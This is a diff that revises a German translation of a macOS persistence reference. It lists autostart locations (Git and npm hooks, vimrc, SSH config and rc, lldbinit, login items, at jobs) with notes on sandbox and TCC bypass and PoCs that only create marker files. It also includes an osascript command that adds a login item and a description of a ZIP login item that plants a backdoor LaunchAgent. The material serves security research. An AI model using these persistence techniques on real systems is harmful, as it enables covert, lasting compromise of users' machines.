+- **Ausführungsidentität:** Der angemeldete Benutzer, unter dem der Benutzerprozess von Karabiner läuft. Welche Berechtigungen der Prozess selbst besitzt und ob er TCC-Zugriff hat, hängt von der App und ihrer Version ab.
 
-Füge für ein entbehrliches Testkonto dieses Regelobjekt zum Array `complex_modifications.rules` des ausgewählten Profils in `karabiner.json` hinzu und behalte den übrigen Inhalt des Profils bei. Drücke F18, um eine harmlose Markierung zu erstellen, und entferne anschließend diese Regel und die Markierung. F18 zu wählen vermeidet, eine gewöhnliche Taste zum Tippen zu ersetzen:
+Fügen Sie für ein Testkonto, das anschließend verworfen werden kann, dieses Regelobjekt zum Array `complex_modifications.rules` des ausgewählten Profils in `karabiner.json` hinzu und lassen Sie den Rest des Profils unverändert. Drücken Sie F18, um eine harmlose Markierungsdatei zu erstellen, und entfernen Sie anschließend diese Regel und die Markierungsdatei. Durch die Wahl von F18 wird keine Taste ersetzt, die normalerweise zum Tippen verwendet wird:
 
 ```json
 {
@@ -805,15 +805,15 @@ Füge für ein entbehrliches Testkonto dieses Regelobjekt zum Array `complex_mod
 }
 ```
 
-Karabiner-Elements war auf dem Testcomputer mit macOS 26.5.2 nicht unter `/Applications` installiert. Daher handelt es sich um einen durch Dokumentation belegten PoC und nicht um ein lokales Laufzeitergebnis.
+Karabiner-Elements war auf dem macOS-26.5.2-Testrechner nicht in `/Applications` installiert. Daher handelt es sich um einen durch Dokumentation gestützten PoC und nicht um ein lokales Laufzeitergebnis.
 
-### Git hooks in einem lokalen Repository
+### <span class="translation-source-anchor" id="git-hooks-in-a-local-repository"></span>Git-Hooks in einem lokalen Repository
 
-- **Schreibziel:** Ein ausführbarer Hook wie `<repo>/.git/hooks/post-checkout`. Falls `core.hooksPath` bereits gesetzt wurde, ist stattdessen das konfigurierte Verzeichnis zu verwenden. Ein als gewöhnliche Quelldatei getrackter Hook wird nicht automatisch in einem Clone installiert.
-- **Trigger:** Die entsprechende Git-Operation. `post-checkout` wird beispielsweise nach `git checkout` oder `git switch` ausgeführt und kann auch nach dem Erstellen eines Clones oder Worktrees laufen. [Gits Hook-Referenz](https://git-scm.com/docs/githooks) führt die Ereignisse und die erforderliche Ausführungsberechtigung auf; [`core.hooksPath`](https://git-scm.com/docs/git-config#Documentation/git-config.txt-corehooksPath) ändert das Verzeichnis, in dem nach Hooks gesucht wird.
-- **Ausführungsidentität:** Das Konto, unter dem Git ausgeführt wird. Der Hook kann nur ausgeführt werden, wenn das effektive Hooks-Verzeichnis des Repositorys für den Akteur beschreibbar ist und der Benutzer später die entsprechende Git-Operation ausführt.
+- **Schreibziel:** Ein ausführbarer Hook wie `<repo>/.git/hooks/post-checkout`. Wenn `core.hooksPath` bereits gesetzt ist, verwende stattdessen das dort konfigurierte Verzeichnis. Ein Hook, der als gewöhnliche, von Git verwaltete Quelldatei committed wurde, wird nicht automatisch in einem Klon installiert.
+- **Auslöser:** Die entsprechende Git-Operation. Beispielsweise wird `post-checkout` nach `git checkout` oder `git switch` ausgeführt; dies kann auch nach dem Klonen oder dem Erstellen eines Worktrees geschehen. [Die Git-Hook-Referenz](https://git-scm.com/docs/githooks) führt die Ereignisse und die Anforderung an das Ausführungsbit auf; [`core.hooksPath`](https://git-scm.com/docs/git-config#Documentation/git-config.txt-corehooksPath) ändert das Verzeichnis, in dem nach Hooks gesucht wird.
+- **Ausführungsidentität:** Das Konto, unter dem Git ausgeführt wird. Der Hook kann nur ausgeführt werden, wenn der Akteur Schreibzugriff auf das tatsächlich verwendete Hook-Verzeichnis des Repositorys hat und der Benutzer später die betreffende Git-Operation ausführt.
 
-Dieser PoC, der nur einen Marker erstellt, legt ein vollständig entbehrliches Repository an, installiert einen Hook und wechselt den Branch. Er wurde mit Apple Git 2.50.1 unter macOS 26.5.2 erfolgreich ausgeführt:
+Dieser PoC, der lediglich einen Marker setzt, erstellt ein vollständig entbehrliches Repository, installiert einen Hook und wechselt den Branch. Er wurde mit Apple Git 2.50.1 unter macOS 26.5.2 erfolgreich ausgeführt:
 
 ```bash
 lab=$(mktemp -d)
@@ -830,12 +830,12 @@ test -e "$lab/ran" && echo 'post-checkout fired'
 rm -r "$lab"
 ```
 
-### npm lifecycle scripts in einem Projekt
+### <span class="translation-source-anchor" id="npm-lifecycle-scripts-in-einem-projekt"></span><span class="translation-source-anchor" id="npm-lifecycle-scripts-in-a-project"></span>npm-Lifecycle-Skripte in einem Projekt
 
-- **Schreibziel:** Die Map `scripts` in der `package.json` eines beschreibbaren Projekts oder eines installierten Dependency-Pakets, dessen Lifecycle-Script der Benutzer ausführen wird. Dies ist ein Hook im Entwicklungsworkflow, keine Ausführung durch das Öffnen eines Verzeichnisses.
-- **Auslöser und Identität:** Ein späteres `npm install` oder `npm ci` mit erlaubten Lifecycle-Scripts führt `preinstall`, `install` und `postinstall` als der Benutzer aus, der npm aufruft. Ein gewöhnliches `npm run <name>` führt außerdem passende `pre<name>`- und `post<name>`-Scripts aus. [npm's lifecycle reference](https://docs.npmjs.com/cli/v11/using-npm/scripts) führt die Events auf; [`ignore-scripts`](https://docs.npmjs.com/cli/v11/commands/npm-install#ignore-scripts) kann Install-Lifecycle-Scripts unterdrücken. Versions- und Richtlinieneinstellungen können ändern, was erlaubt ist. Prüfen Sie daher die npm-Version des Ziels.
+- **Schreibziel:** Die `scripts`-Map in der `package.json` eines beschreibbaren Projekts oder ein installiertes Abhängigkeitspaket, dessen Lifecycle-Skript der Benutzer ausführen wird. Dies ist ein Hook im Entwicklungsworkflow und keine Ausführung durch das Öffnen eines Verzeichnisses.
+- **Auslöser und Ausführungskontext:** Ein späteres `npm install` oder `npm ci` führt, sofern Lifecycle-Skripte erlaubt sind, `preinstall`, `install` und `postinstall` mit den Rechten des Benutzers aus, der npm aufruft. Auch ein gewöhnliches `npm run <name>` führt passende `pre<name>`- und `post<name>`-Skripte aus. [Die npm-Referenz zu Lifecycle-Skripten](https://docs.npmjs.com/cli/v11/using-npm/scripts) führt die Ereignisse auf; [`ignore-scripts`](https://docs.npmjs.com/cli/v11/commands/npm-install#ignore-scripts) kann Lifecycle-Skripte bei der Installation unterdrücken. Versions- und Richtlinieneinstellungen können beeinflussen, was erlaubt ist. Prüfen Sie daher die npm-Version des Zielsystems.
 
-Dieser PoC, der lediglich einen Marker setzt, wurde mit lokalem npm in einem temporären, leeren Verzeichnis ausgeführt. Er lädt keine Dependencies herunter und verändert das Projekt eines Benutzers nicht:
+Dieser PoC, der lediglich eine Markierung setzt, wurde mit lokalem npm in einem temporären, leeren Verzeichnis ausgeführt. Er lädt keine Abhängigkeiten herunter und verändert kein Projekt eines Benutzers:
 
 ```bash
 lab=$(mktemp -d)
@@ -848,15 +848,15 @@ test -e "$lab/marker-preinstall" && test -e "$lab/marker-postinstall" && echo 'b
 rm -r "$lab"
 ```
 
-Dies unterscheidet sich von Python-Interpreter-Startdateien: npm muss die entsprechende Installations- oder Run-Aktion ausführen, während Python-`site`-Code bei einem gewöhnlichen Interpreter-Aufruf geladen werden kann. Allgemeine `Makefile`-Targets und Build-Task-Definitionen erfordern ebenfalls, dass der Benutzer oder ein bereits konfiguriertes Tool das jeweilige Target aufruft; sie sind keine eigenständigen OS-Autostartpfade.
+Dies unterscheidet sich von Startdateien des Python-Interpreters: npm muss die betreffende Installations- oder Ausführungsaktion durchführen, während Python-`site`-Code bei einem gewöhnlichen Aufruf des Interpreters geladen werden kann. Auch generische `Makefile`-Targets und Definitionen von Build-Tasks setzen voraus, dass der Benutzer oder ein bereits konfiguriertes Tool das jeweilige Target aufruft; sie sind keine eigenständigen Autostart-Pfade des Betriebssystems.
 
-### Vim-Startkonfiguration
+### <span class="translation-source-anchor" id="vim-startup-configuration"></span>Vim-Startkonfiguration
 
-- **Schreibziel:** `~/.vimrc` für den Benutzer, der Vim startet (oder eine andere Startdatei, die Vim gemäß seiner Initialisierungsreihenfolge auswählt). [Vims Startreferenz](https://vimhelp.org/starting.txt.html) dokumentiert die Datei sowie die Overrides `VIMINIT`/`EXINIT`.
-- **Auslöser:** Ein anschließender gewöhnlicher Vim-Start, der diese Konfiguration lädt. Vim umgeht die Benutzer-vimrc mit `-u NONE`. Dies ist eine editorspezifische Ausführung und kein OS-Login-Auslöser.
+- **Schreibziel:** `~/.vimrc` für den Benutzer, der Vim starten wird (oder eine andere Startdatei, die gemäß Vims Initialisierungsreihenfolge ausgewählt wird). [Vims Referenz zum Startvorgang](https://vimhelp.org/starting.txt.html) dokumentiert die Datei und die Überschreibungen durch `VIMINIT`/`EXINIT`.
+- **Auslöser:** Ein anschließender gewöhnlicher Vim-Start, bei dem diese Konfiguration geladen wird. Vims `-u NONE` umgeht die vimrc des Benutzers. Dies ist eine editorspezifische Ausführung, kein durch eine Betriebssystemanmeldung ausgelöster Start.
 - **Ausführungsidentität:** Das Konto des Vim-Benutzers.
 
-Der folgende isolierte PoC wurde mit macOS-`/usr/bin/vim` ausgeführt; er schreibt keine echten Vim-Einstellungen oder geöffneten Dokumente:
+Der folgende isolierte PoC wurde mit dem `/usr/bin/vim` von macOS ausgeführt; er schreibt weder echte Vim-Einstellungen noch geöffnete Dokumente:
 
 ```bash
 lab=$(mktemp -d)
@@ -866,15 +866,15 @@ test -e "$lab/marker" && echo 'vimrc fired'
 rm -r "$lab"
 ```
 
-Neovim verfügt über einen separaten Benutzerkonfigurationspfad, `$XDG_CONFIG_HOME/nvim/init.lua` oder `init.vim`, und lädt laut seiner [Startup-Dokumentation](https://neovim.io/doc/user/starting/) außerdem Skripte aus den `plugin/`-Runtime-Verzeichnissen. Neovim war auf dem Testgerät mit macOS 26.5.2 nicht installiert, daher wurde diese Variante dort nicht ausgeführt.
+Neovim verfügt über einen separaten Pfad für die Benutzerkonfiguration, `$XDG_CONFIG_HOME/nvim/init.lua` oder `init.vim`, und lädt auch Skripte in seinem `plugin/` Laufzeitverzeichnisse gemäß seiner [Dokumentation zum Start](https://neovim.io/doc/user/starting/). Neovim war auf dem macOS-26.5.2-Testgerät nicht installiert, daher wurde diese Variante dort nicht ausgeführt.
 
-### SSH-Client-Konfigurationsbefehle
+### <span class="translation-source-anchor" id="ssh-client-konfigurationsbefehle"></span><span class="translation-source-anchor" id="ssh-client-configuration-commands"></span>Befehle für die SSH-Client-Konfiguration
 
-- **Schreibziel:** `~/.ssh/config` oder eine andere Datei, die bereits eingebunden wird. Dies ist eine **Client**-Konfigurationsdatei; sie ist von der unten beschriebenen serverseitigen `~/.ssh/rc` getrennt.
-- **Auslöser:** Ein passender `ssh`-Aufruf. `Match exec` führt einen lokalen Befehl aus, während der Client seine Konfiguration auswertet, auch bei `ssh -G`, das die Konfiguration ausgibt, ohne eine Verbindung herzustellen. `ProxyCommand` wird ausgeführt, wenn der Client eine passende Verbindung herstellt. `LocalCommand` wird erst nach einer erfolgreichen Verbindung ausgeführt und setzt `PermitLocalCommand yes` voraus (Standardwert ist `no`). Diese Befehle unterscheiden sich in Zeitpunkt und Voraussetzungen; ein Schreibvorgang allein führt sie nicht aus. Siehe die [OpenSSH-Referenz `ssh_config(5)`](https://github.com/openssh/openssh-portable/blob/master/ssh_config.5).
-- **Ausführungsidentität:** Der lokale Benutzer, der `ssh` ausführt. Ein passender Host, eine anwendbare Konfigurationsdatei und alle erforderlichen Verbindungen sind nötig. Mit `ssh -F` lässt sich eine andere Konfigurationsdatei auswählen.
+- **Schreibziel:** `~/.ssh/config`, oder einer anderen Datei, die sie bereits einbindet. Dies ist eine **Client**-Konfigurationsdatei; sie ist von der serverseitigen getrennt `~/.ssh/rc` nachfolgend beschrieben.
+- **Auslöser:** Ein passender `ssh` Aufruf. `Match exec` führt einen lokalen Befehl aus, während der Client seine Konfiguration auswertet, selbst bei `ssh -G`, womit die Konfiguration ausgegeben wird, ohne eine Verbindung herzustellen. `ProxyCommand` wird ausgeführt, wenn der Client eine passende Verbindung herstellt. `LocalCommand` wird erst nach einer erfolgreichen Verbindung ausgeführt und erfordert `PermitLocalCommand yes` (der Standardwert ist `no`). Diese haben unterschiedliche Ausführungszeitpunkte und Voraussetzungen; das bloße Schreiben führt sie nicht aus. Siehe die ursprüngliche [OpenSSH `ssh_config(5)`](https://github.com/openssh/openssh-portable/blob/master/ssh_config.5).
+- **Ausführungsidentität:** Der ausführende lokale Benutzer `ssh`. Ein passender Host, eine anwendbare Konfigurationsdatei und jede erforderliche Verbindung sind notwendig. `ssh -F` kann eine andere Konfigurationsdatei auswählen.
 
-Dieser PoC, der nur eine Markierung schreibt, wurde mit Apples SSH-Client unter macOS 26.5.2 ausgeführt. `-G` testet `Match exec`, ohne eine Netzwerkverbindung herzustellen oder die echte SSH-Konfiguration des Benutzers einzulesen:
+Dieser PoC, der nur einen Marker verwendet, wurde mit dem SSH-Client von Apple unter macOS 26.5.2 ausgeführt. `-G` Übungen `Match exec` ohne eine Netzwerkverbindung herzustellen oder die tatsächliche SSH-Konfiguration des Benutzers zu lesen:
 
 ```bash
 lab=$(mktemp -d)
@@ -887,12 +887,12 @@ test -e "$lab/marker" && echo 'Match exec fired'
 rm -r "$lab"
 ```
 
-### Debugger-Initialisierungsdateien
+### <span class="translation-source-anchor" id="debugger-initialisierungsdateien"></span><span class="translation-source-anchor" id="debugger-initialization-files"></span>Initialisierungsdateien des Debuggers
 
-- **Schreibziel:** `~/.lldbinit` oder die Datei mit höherer Priorität für die jeweilige Anwendung, z. B. `~/.lldbinit-lldb`. LLDB liest eine davon beim Start des Debuggers. Eine `.lldbinit` im aktuellen Verzeichnis wird **nicht** standardmäßig ausgeführt; der Benutzer muss `target.load-cwd-lldbinit` aktivieren oder `--local-lldbinit` übergeben. Siehe das [LLDB-Handbuch](https://lldb.llvm.org/man/lldb.html).
-- **Auslöser und Identität:** Der Benutzer startet LLDB ohne `--no-lldbinit`; Befehle werden mit den Rechten dieses Benutzers ausgeführt. Allein das Öffnen eines Projekts bedeutet nicht, dass dessen `.lldbinit` ausgeführt wird.
+- **Schreibziel:** `~/.lldbinit` oder die höher priorisierte anwendungsspezifische Datei wie `~/.lldbinit-lldb`. LLDB liest beim Start des Debuggers eine davon. Eine `.lldbinit` im aktuellen Verzeichnis wird standardmäßig **nicht** ausgeführt; der Benutzer muss `target.load-cwd-lldbinit` aktivieren oder `--local-lldbinit` übergeben. Siehe das [LLDB-Handbuch](https://lldb.llvm.org/man/lldb.html).
+- **Auslöser und Identität:** Der Benutzer startet LLDB ohne `--no-lldbinit`; die Befehle werden mit den Rechten dieses Benutzers ausgeführt. Das bloße Öffnen eines Projekts bedeutet nicht, dass die `.lldbinit` des Projekts ausgeführt wird.
 
-Der folgende reine Marker-Test wurde mit LLDB unter macOS 26.5.2 in einem isolierten Home-Verzeichnis und Arbeitsverzeichnis ausgeführt:
+Der folgende Test, der nur einen Marker verwendete, wurde mit LLDB unter macOS 26.5.2 in einer isolierten Home- und Arbeitsverzeichnisumgebung durchgeführt:
 
 ```bash
 lab=$(mktemp -d)
@@ -902,56 +902,56 @@ test -e "$lab/marker" && echo 'lldbinit fired'
 rm -r "$lab"
 ```
 
-For **GDB** listet die [upstream startup documentation](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Startup.html) für macOS `$HOME/Library/Preferences/gdb/gdbinit` und anschließend `~/.gdbinit` auf. Eine `.gdbinit` im aktuellen Verzeichnis unterliegt dem [auto-load safe path](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Auto_002dloading-safe-path.html), und `-nx`/`-nh` unterdrücken Initialisierungsdateien. GDB war auf dem Test-Mac nicht installiert, daher wurde diese Variante lokal nicht ausgeführt.
+Für **GDB** führt die [Upstream-Dokumentation zum Startverhalten](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Startup.html) unter macOS zuerst `$HOME/Library/Preferences/gdb/gdbinit` und dann `~/.gdbinit` auf. Eine `.gdbinit` im aktuellen Verzeichnis unterliegt dem [sicheren Pfad für das automatische Laden](https://sourceware.org/gdb/current/onlinedocs/gdb.html/Auto_002dloading-safe-path.html), und `-nx`/`-nh` unterdrücken Initialisierungsdateien. GDB war auf dem Test-Mac nicht installiert, daher wurde diese Variante nicht lokal ausgeführt.
 
 ### SSHRC
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0006/](https://theevilbit.github.io/beyond/beyond_0006/)<sup>[[14]](#references)</sup>
+Beschreibung: [https://theevilbit.github.io/beyond/beyond_0006/](https://theevilbit.github.io/beyond/beyond_0006/)<sup>[[14]](#references)</sup>
 
-- Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - SSH muss jedoch aktiviert und verwendet werden
-- TCC-Bypass: [✅](https://emojipedia.org/check-mark-button)
-  - SSH-Nutzung, um FDA-Zugriff zu erhalten
+- Nützlich zur Umgehung der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Dafür muss ssh jedoch aktiviert und verwendet werden
+- TCC-Umgehung: [✅](https://emojipedia.org/check-mark-button)
+  - SSH hatte früher FDA-Zugriff
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-12"></span>Speicherort
 
 - **`~/.ssh/rc`**
-  - **Auslöser**: Anmeldung via SSH
+  - **Auslöser**: Anmeldung über ssh
 - **`/etc/ssh/sshrc`**
-  - Root erforderlich
-  - **Auslöser**: Anmeldung via SSH
+  - Root-Rechte erforderlich
+  - **Auslöser**: Anmeldung über ssh
 
 > [!CAUTION]
-> Zum Aktivieren von SSH ist Full Disk Access erforderlich:
+> Zum Aktivieren von ssh ist vollständiger Festplattenzugriff erforderlich:
 >
 > ```bash
 > sudo systemsetup -setremotelogin on
 > ```
 
-#### Beschreibung & Ausnutzung
+#### <span class="translation-source-anchor" id="description--exploitation-9"></span>Beschreibung & Ausnutzung
 
-Standardmäßig werden die Skripte **`/etc/ssh/sshrc`** und **`~/.ssh/rc`** ausgeführt, wenn sich ein Benutzer **über SSH anmeldet**, sofern in `/etc/ssh/sshd_config` nicht `PermitUserRC no` gesetzt ist.<sup>[[14]](#references)</sup>
+Sofern nicht `PermitUserRC no` in `/etc/ssh/sshd_config` festgelegt ist, werden standardmäßig die Skripte **`/etc/ssh/sshrc`** und **`~/.ssh/rc`** ausgeführt, wenn sich ein Benutzer **über SSH anmeldet**.<sup>[[14]](#references)</sup>
 
-### **Anmeldeobjekte**
+### <span class="translation-source-anchor" id="login-items"></span>**Anmeldeobjekte**
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0003/](https://theevilbit.github.io/beyond/beyond_0003/)<sup>[[15]](#references)</sup>
+Ausführlicher Bericht: [https://theevilbit.github.io/beyond/beyond_0003/](https://theevilbit.github.io/beyond/beyond_0003/)<sup>[[15]](#references)</sup>
 
 - Nützlich, um die Sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Dazu musst du `osascript` mit Argumenten ausführen
-- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
+  - Dazu muss jedoch `osascript` mit Argumenten ausgeführt werden
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherorte
+#### <span class="translation-source-anchor" id="locations-3"></span>Speicherorte
 
-- **Registrierte Login-Item-Hilfs-App:** `<MainApp>.app/Contents/Library/LoginItems/<Helper>.app` (üblicher Speicherort in einem App-Bundle).
-  - **Auslöser:** Die Registrierung kann den Helfer sofort starten; bei späteren Benutzeranmeldungen wird er dann erneut gestartet, sofern er genehmigt wurde.
-- **Registrierter gebündelter Agent/Daemon:** `<MainApp>.app/Contents/Library/LaunchAgents/<name>.plist` oder `Contents/Library/LaunchDaemons/<name>.plist`.
-  - **Auslöser:** Ein genehmigter Agent kann bei der Registrierung und bei späteren Anmeldungen starten; ein genehmigter Daemon startet beim Systemstart. Für einen Daemon ist eine Admin-Genehmigung erforderlich.
+- **Registrierte Anmeldeobjekt-Hilfs-App:** `<MainApp>.app/Contents/Library/LoginItems/<Helper>.app` (üblicher Speicherort innerhalb eines App-Bundles).
+  - **Auslöser:** Die Registrierung kann die Hilfs-App sofort starten; danach startet sie bei späteren Benutzeranmeldungen, sofern sie genehmigt wurde.
+- **Registrierter Agent/Daemon innerhalb eines App-Bundles:** `<MainApp>.app/Contents/Library/LaunchAgents/<name>.plist` oder `Contents/Library/LaunchDaemons/<name>.plist`.
+  - **Auslöser:** Ein genehmigter Agent kann bei der Registrierung und bei späteren Anmeldungen starten; ein genehmigter Daemon startet beim Systemstart. Ein Daemon erfordert die Genehmigung durch einen Administrator.
 
-#### Beschreibung
+#### <span class="translation-source-anchor" id="description-3"></span>Beschreibung
 
-Unter **Systemeinstellungen → Allgemein → Anmeldeobjekte & Erweiterungen** können Benutzer Anmelde- und Hintergrundobjekte überprüfen. macOS 13 und neuere Versionen bieten [`SMAppService`](https://developer.apple.com/documentation/servicemanagement/smappservice), um gebündelte Anmeldeobjekte, LaunchAgents und LaunchDaemons zu registrieren. Das Verhalten von [`register()`](https://developer.apple.com/documentation/servicemanagement/smappservice/register%28%29) hängt vom Typ und Genehmigungsstatus ab. **Es reicht nicht aus, einen Helfer in ein App-Bundle zu schreiben, um ein neues Anmeldeobjekt zu registrieren.** Umgekehrt kann eine Änderung der ausführbaren Datei eines bereits registrierten, beschreibbaren Helfers dessen nächsten Start beeinflussen, ohne dass eine neue Registrierung erforderlich ist. Überprüfe zuerst den tatsächlichen Pfad und die Code-Signing-Prüfungen.
+Unter **Systemeinstellungen → Allgemein → Anmeldeobjekte & Erweiterungen** können Benutzer Anmeldeobjekte und Hintergrundobjekte überprüfen. macOS 13 und neuere Versionen stellen [`SMAppService`](https://developer.apple.com/documentation/servicemanagement/smappservice) bereit, um in App-Bundles enthaltene Anmeldeobjekte, Launch Agents und Launch Daemons zu registrieren. Das [`register()` Verhalten](https://developer.apple.com/documentation/servicemanagement/smappservice/register%28%29) unterscheidet sich je nach Typ und Genehmigungsstatus. **Eine Hilfs-App in ein App-Bundle zu schreiben, reicht nicht aus, um ein neues Anmeldeobjekt zu registrieren.** Ist dagegen die ausführbare Datei einer bereits registrierten Hilfs-App beschreibbar, kann eine Änderung dieser Datei ihren nächsten Start beeinflussen, ohne dass eine erneute Registrierung erforderlich ist; prüfen Sie zuvor den tatsächlichen Pfad und die Code-Signing-Prüfungen.
 
-Im Folgenden findest du eine schreibgeschützte Methode, um gebündelte Helfer auf einem Mac zu suchen; dabei wird keiner davon registriert oder gestartet:
+Im Folgenden wird eine schreibgeschützte Möglichkeit beschrieben, auf einem Mac nach Hilfs-Apps innerhalb von App-Bundles zu suchen; dabei wird keine davon registriert oder gestartet:
 
 ```bash
 find /Applications -path '*/Contents/Library/LoginItems/*.app' -o \
@@ -959,9 +959,9 @@ find /Applications -path '*/Contents/Library/LoginItems/*.app' -o \
   -path '*/Contents/Library/LaunchDaemons/*.plist' 2>/dev/null
 ```
 
-Bei einer gebündelten Launch-plist ist `BundleProgram` relativ zum Stammverzeichnis des App-Bundles aufzulösen (z. B. `Contents/MacOS/Helper`), wie in [Apples Anleitung zur Migration von Service Management](https://developer.apple.com/documentation/servicemanagement/updating-helper-executables-from-earlier-versions-of-macos) angegeben. Eine schreibgeschützte Bestandsaufnahme von `/Applications` auf dem Research-Mac ergab 14 gebündelte Helper-Einträge und fünf `BundleProgram`-Deklarationen; alle fünf Ziele wurden aufgelöst, und zwei bestanden eine Prüfung auf Schreibbarkeit durch den Benutzer. Diese Prüfung belegt **nicht**, dass einer der beiden Helper registriert oder aktiviert ist, nach der Signaturvalidierung ausführbar ist oder von einer Sandbox erreicht werden kann. `sfltool dumpbtm` listete auf diesem Mac 150 benannte Einträge auf; es ist ein Hilfsmittel zur Überprüfung und kein Test dafür, dass jeder Eintrag ausgeführt wird.
+Bei einer gebündelten Launch-Plist wird `BundleProgram` **relativ zum Stammverzeichnis des App-Bundles** aufgelöst (zum Beispiel `Contents/MacOS/Helper`), wie [Apples Anleitung zur Migration von Service Management](https://developer.apple.com/documentation/servicemanagement/updating-helper-executables-from-earlier-versions-of-macos) vorgibt. Eine schreibgeschützte Bestandsaufnahme mit `/Applications` auf dem Forschungs-Mac fand 14 Einträge für gebündelte Hilfsprogramme und fünf `BundleProgram`-Deklarationen; alle fünf Ziele ließen sich auflösen, und zwei bestanden eine Prüfung auf Schreibbarkeit durch den Benutzer. Diese Prüfung belegt **nicht**, dass eines der beiden Hilfsprogramme registriert, aktiviert, nach der Signaturprüfung ausführbar oder aus einer Sandbox erreichbar ist. `sfltool dumpbtm` listete auf diesem Mac 150 Datensätze mit Namen auf; es dient als Inspektionshilfe und ist kein Nachweis dafür, dass jeder Datensatz ausgeführt wird.
 
-Ältere Anmeldeobjekte können auch über Apple Events verwaltet werden. Sie lassen sich über die Befehlszeile auflisten, hinzufügen und entfernen, wobei das Hinzufügen die dauerhafte Anmeldekonfiguration des Benutzers ändert und möglicherweise eine Genehmigung für Automation erfordert:<sup>[[15]](#references)</sup>
+Ältere Anmeldeobjekte lassen sich auch über Apple-Events verwalten. Sie können über die Befehlszeile aufgelistet, hinzugefügt und entfernt werden. Das Hinzufügen ändert allerdings die dauerhaft gespeicherte Anmeldekonfiguration des Benutzers und kann eine Automation-Genehmigung erfordern:<sup>[[15]](#references)</sup>
 
 ```bash
 #List all items:
@@ -974,52 +974,52 @@ osascript -e 'tell application "System Events" to make login item at end with pr
 osascript -e 'tell application "System Events" to delete login item "itemname"'
 ```
 
-`~/Library/Application Support/com.apple.backgroundtaskmanagementagent` ist ein Implementierungsdetail und kein unterstützter Speicherort, um einfach durch Schreiben einer Datei eine Payload zu installieren. Die ältere API `SMLoginItemSetEnabled` wird für neue Helfer durch `SMAppService` ersetzt; der frühere Pfad `/var/db/com.apple.xpc.launchd/loginitems.501.plist` auf dieser Seite war auf dem Testcomputer mit macOS 26.5.2 nicht vorhanden. Verwende zur Bewertung moderner Login Items die Registrierungs-API und den Systemstatus der Benutzeroberfläche, nicht einen angenommenen Datenbankpfad.
+`~/Library/Application Support/com.apple.backgroundtaskmanagementagent` ist ein Implementierungsdetail und kein unterstützter Ort, an dem sich durch einfaches Schreiben einer Datei eine Payload installieren lässt. Die ältere `SMLoginItemSetEnabled`-API wurde für neue Hilfsprogramme durch `SMAppService` abgelöst; der zuvor auf dieser Seite genannte Pfad `/var/db/com.apple.xpc.launchd/loginitems.501.plist` war auf dem Testrechner mit macOS 26.5.2 nicht vorhanden. Verwende bei der Beurteilung moderner Login-Items die Registrierungs-API und den in der Systemoberfläche angezeigten Status statt eines angenommenen Datenbankpfads.
 
-### ZIP als Login Item
+### <span class="translation-source-anchor" id="zip-as-login-item"></span>ZIP als Login-Item
 
-(Siehe vorherigen Abschnitt über Login Items, dies ist eine Erweiterung)
+(Siehe den vorherigen Abschnitt über Login-Items; dies ist eine Ergänzung.)
 
-Wenn du eine **ZIP**-Datei als **Login Item** speicherst, öffnet **`Archive Utility`** sie. Wenn die ZIP-Datei beispielsweise in `~/Library` gespeichert ist und den Ordner **`LaunchAgents/file.plist`** mit einer Backdoor enthält, wird dieser Ordner erstellt (standardmäßig ist er nicht vorhanden) und die plist wird hinzugefügt. Wenn sich der Benutzer das nächste Mal anmeldet, wird die in der plist angegebene **Backdoor ausgeführt**.
+Wenn du eine **ZIP**-Datei als **Login-Item** speicherst, öffnet **`Archive Utility`** sie. Wenn die ZIP-Datei beispielsweise in **`~/Library`** gespeichert war und den Ordner **`LaunchAgents/file.plist`** mit einer Backdoor enthielt, wird dieser Ordner erstellt (standardmäßig ist er nicht vorhanden) und die plist hinzugefügt. Wenn sich der Benutzer das nächste Mal anmeldet, wird **die in der plist angegebene Backdoor ausgeführt**.
 
-Eine weitere Möglichkeit wäre, die Dateien **`.bash_profile`** und **`.zshenv`** im HOME-Verzeichnis des Benutzers zu erstellen, sodass diese Technik weiterhin funktioniert, falls der Ordner LaunchAgents bereits vorhanden ist.
+Eine weitere Möglichkeit wäre, die Dateien **`.bash_profile`** und **`.zshenv`** im HOME-Verzeichnis des Benutzers zu erstellen. So würde diese Technik auch dann funktionieren, wenn der Ordner LaunchAgents bereits vorhanden ist.
 
 ### At
 
-Writeup: [https://theevilbit.github.io/beyond/beyond_0014/](https://theevilbit.github.io/beyond/beyond_0014/)<sup>[[16]](#references)</sup>
+Ausarbeitung: [https://theevilbit.github.io/beyond/beyond_0014/](https://theevilbit.github.io/beyond/beyond_0014/)<sup>[[16]](#references)</sup>
 
-- Nützlich, um die sandbox zu umgehen: [✅](https://emojipedia.org/check-mark-button)
-  - Du musst jedoch **`at`** **ausführen**, und es muss **aktiviert** sein
-- TCC-Bypass: [🔴](https://emojipedia.org/large-red-circle)
+- Nützlich zum Umgehen der Sandbox: [✅](https://emojipedia.org/check-mark-button)
+  - Dafür musst du jedoch **`at`** **ausführen**, und es muss **aktiviert** sein
+- TCC-Umgehung: [🔴](https://emojipedia.org/large-red-circle)
 
-#### Speicherort
+#### <span class="translation-source-anchor" id="location-13"></span>Ort
 
-- **`at`** muss **ausgeführt** werden und **aktiviert** sein
+- Du musst **`at`** **ausführen**, und es muss **aktiviert** sein
 
-#### **Beschreibung**
+#### <span class="translation-source-anchor" id="description-4"></span>**Beschreibung**
 
-`at`-Aufgaben dienen dazu, **einmalige Aufgaben zu planen**, die zu bestimmten Zeiten ausgeführt werden. Anders als Cron-Jobs werden `at`-Aufgaben nach der Ausführung automatisch entfernt. Wichtig ist, dass diese Aufgaben Systemneustarts überdauern, wodurch sie unter bestimmten Bedingungen ein potenzielles Sicherheitsrisiko darstellen.<sup>[[16]](#references)</sup>
